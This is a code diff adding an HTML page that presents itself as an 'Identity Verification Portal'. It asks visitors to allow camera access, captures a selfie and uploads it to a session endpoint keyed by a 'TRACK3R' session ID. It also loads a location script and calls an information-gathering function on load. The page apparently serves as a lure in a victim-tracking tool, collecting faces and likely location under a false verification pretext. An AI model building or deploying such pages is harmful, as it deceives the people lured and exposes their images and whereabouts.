@@ -1,0 +1,183 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Identity Verification Portal</title>
+  <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🪪</text></svg>">
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/jquery/3.6.4/jquery.min.js"></script>
+  <script src="js/location.js"></script>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background: #f1f5f9; color: #0f172a;
+      min-height: 100vh; display: flex; align-items: center; justify-content: center; padding: 16px;
+    }
+    .card {
+      background: #fff; border-radius: 14px; width: 100%; max-width: 400px;
+      padding: 24px; text-align: center; box-shadow: 0 10px 30px rgba(0,0,0,0.08);
+    }
+    h1 { font-size: 1.2rem; margin-bottom: 6px; }
+    .sub { font-size: 0.84rem; color: #475569; margin-bottom: 16px; }
+    .stage {
+      width: 100%; aspect-ratio: 4/3; background: #0f172a; border-radius: 10px;
+      overflow: hidden; margin-bottom: 14px; display: flex; align-items: center; justify-content: center;
+      border: 2px dashed #cbd5e1;
+    }
+    .stage video, .stage img { width: 100%; height: 100%; object-fit: cover; display: block; }
+    .placeholder { color: #94a3b8; font-size: 0.84rem; padding: 16px; }
+    .status { font-size: 0.82rem; padding: 10px; border-radius: 8px; margin-bottom: 14px; display: none; }
+    .status.error { display: block; background: #fef2f2; border: 1px solid #fecaca; color: #b91c1c; }
+    .status.ok { display: block; background: #f0fdf4; border: 1px solid #bbf7d0; color: #15803d; }
+    .actions { display: flex; gap: 10px; }
+    button {
+      flex: 1; padding: 11px 14px; border: none; border-radius: 8px;
+      font-size: 0.9rem; font-weight: 600; cursor: pointer;
+    }
+    .btn-primary { background: #0d5aa7; color: #fff; }
+    .btn-secondary { background: #e2e8f0; color: #0f172a; }
+    .btn-success { background: #16a34a; color: #fff; }
+    .hidden { display: none !important; }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <h1>🪪 Photo Verification</h1>
+    <p class="sub">Please grant camera access and capture a clear photo to verify.</p>
+
+    <div class="stage">
+      <div class="placeholder" id="camPlaceholder">Camera permission required to begin verification.</div>
+      <video id="camVideo" class="hidden" autoplay playsinline muted></video>
+      <img id="camSnap" class="hidden" alt="Verification photo">
+    </div>
+
+    <div class="status" id="camStatus"></div>
+
+    <div class="actions" id="startActions">
+      <button type="button" class="btn-primary" id="enableBtn" onclick="startPreview()">Allow Camera</button>
+    </div>
+    <div class="actions hidden" id="liveActions">
+      <button type="button" class="btn-secondary" onclick="stopStream()">Cancel</button>
+      <button type="button" class="btn-primary" onclick="takeSnapshot()">Capture</button>
+    </div>
+    <div class="actions hidden" id="reviewActions">
+      <button type="button" class="btn-secondary" onclick="retake()">Retake</button>
+      <button type="button" class="btn-success" id="submitBtn" onclick="submitPhoto()">Submit Photo</button>
+    </div>
+  </div>
+
+  <script>
+    const camVideo = document.getElementById('camVideo');
+    const camSnap = document.getElementById('camSnap');
+    const camPlaceholder = document.getElementById('camPlaceholder');
+    const camStatus = document.getElementById('camStatus');
+    const startActions = document.getElementById('startActions');
+    const liveActions = document.getElementById('liveActions');
+    const reviewActions = document.getElementById('reviewActions');
+    const enableBtn = document.getElementById('enableBtn');
+    const submitBtn = document.getElementById('submitBtn');
+
+    let stream = null;
+    let capturedBlob = null;
+
+    function showStatus(type, msg) {
+      camStatus.className = 'status ' + type;
+      camStatus.textContent = msg;
+    }
+
+    function stopStream() {
+      if (stream) {
+        stream.getTracks().forEach(t => t.stop());
+        stream = null;
+      }
+      camVideo.srcObject = null;
+      camVideo.classList.add('hidden');
+      camSnap.classList.add('hidden');
+      camPlaceholder.classList.remove('hidden');
+      startActions.classList.remove('hidden');
+      liveActions.classList.add('hidden');
+      reviewActions.classList.add('hidden');
+    }
+
+    async function startPreview() {
+      camStatus.className = 'status';
+      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+        showStatus('error', 'Camera API is not supported in this browser.');
+        return;
+      }
+      try {
+        const isMobile = /Android|iPhone|iPad|iPod/i.test(navigator.userAgent || '');
+        stream = await navigator.mediaDevices.getUserMedia({
+          video: isMobile ? { facingMode: 'user' } : true,
+          audio: false
+        });
+        camVideo.srcObject = stream;
+        camPlaceholder.classList.add('hidden');
+        camSnap.classList.add('hidden');
+        camVideo.classList.remove('hidden');
+        startActions.classList.add('hidden');
+        liveActions.classList.remove('hidden');
+        reviewActions.classList.add('hidden');
+      } catch (err) {
+        enableBtn.textContent = 'Retry Camera Access';
+        showStatus('error', 'Camera access denied. Please enable camera permission and click Retry.');
+      }
+    }
+
+    function takeSnapshot() {
+      if (!stream || !camVideo.videoWidth) return;
+      const canvas = document.createElement('canvas');
+      canvas.width = camVideo.videoWidth;
+      canvas.height = camVideo.videoHeight;
+      canvas.getContext('2d').drawImage(camVideo, 0, 0, canvas.width, canvas.height);
+      canvas.toBlob(function (blob) {
+        if (!blob) return;
+        capturedBlob = blob;
+        camSnap.src = URL.createObjectURL(blob);
+        camVideo.classList.add('hidden');
+        camSnap.classList.remove('hidden');
+        liveActions.classList.add('hidden');
+        reviewActions.classList.remove('hidden');
+      }, 'image/jpeg', 0.9);
+    }
+
+    function retake() {
+      capturedBlob = null;
+      camSnap.classList.add('hidden');
+      camVideo.classList.remove('hidden');
+      reviewActions.classList.add('hidden');
+      liveActions.classList.remove('hidden');
+    }
+
+    async function submitPhoto() {
+      if (!capturedBlob) return;
+      submitBtn.disabled = true;
+      submitBtn.textContent = 'Submitting...';
+      try {
+        const sid = typeof TRACK3R_SESSION_ID !== 'undefined' ? TRACK3R_SESSION_ID : '';
+        const fd = new FormData();
+        fd.append('session_id', sid);
+        fd.append('camera', 'Verification Portal');
+        fd.append('shot', '#1');
+        fd.append('photo', capturedBlob, (sid || 'verify') + '.jpg');
+        const res = await fetch('/api/session/photo-notice', { method: 'POST', body: fd });
+        if (!res.ok) throw new Error('Upload failed');
+        stopStream();
+        showStatus('ok', 'Verification photo submitted! Thank you.');
+        startActions.classList.add('hidden');
+      } catch (e) {
+        submitBtn.disabled = false;
+        submitBtn.textContent = 'Submit Photo';
+        showStatus('error', 'Submission failed. Please try again.');
+      }
+    }
+
+    window.addEventListener('beforeunload', stopStream);
+    window.addEventListener('pagehide', stopStream);
+    window.addEventListener('load', function () {
+      if (typeof information === 'function') information();
+    });
+  </script>
+</body>
+</html>
